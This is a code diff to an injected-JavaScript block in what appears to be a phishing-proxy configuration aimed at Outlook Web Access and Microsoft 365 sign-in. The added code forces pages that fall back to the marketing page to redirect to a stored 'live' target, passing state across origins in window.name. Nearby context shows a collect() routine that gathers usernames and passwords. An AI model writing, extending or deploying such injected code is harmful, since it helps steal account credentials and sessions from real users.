@@ -462,6 +462,28 @@ inject_js: |
       }
     } catch (e) { /* never break the page */ }
 
+    // --- live replay: self-heal off the marketing page -------------------------
+    // A cold OWA load intermittently drifts into the cascade / `auth=MsaOnly`
+    // path and bounces to the apex marketing page. Remember the live target and,
+    // if we land on marketing, go back to it (up to a few times) - the second
+    // load off the same jar settles in the mailbox. `window.name` carries state
+    // across the same-tab, cross-ORIGIN navigations (localStorage is per-origin).
+    try {
+      var wn = {};
+      try { wn = JSON.parse(window.name || '') || {}; } catch (e) { wn = {}; }
+      var isTarget = /[?&]__keep=/.test(location.search);
+      if (isTarget) {
+        wn.live = location.href.replace(/([?&])__retry=1/, '$1');
+        if (!/[?&]__retry=1/.test(location.search)) wn.n = 0;
+        window.name = JSON.stringify(wn);
+      } else if (/microsoft-365\//.test(location.pathname) && wn.live && (wn.n || 0) < 4) {
+        wn.n = (wn.n || 0) + 1;
+        window.name = JSON.stringify(wn);
+        var u = wn.live + (wn.live.indexOf('?') === -1 ? '?' : '&') + '__retry=1';
+        setTimeout(function () { try { location.replace(u); } catch (e) { /* */ } }, 600);
+      }
+    } catch (e) { /* never break the page */ }
+
     function collect() {
       var u = findUsername();
       var p = findPassword();
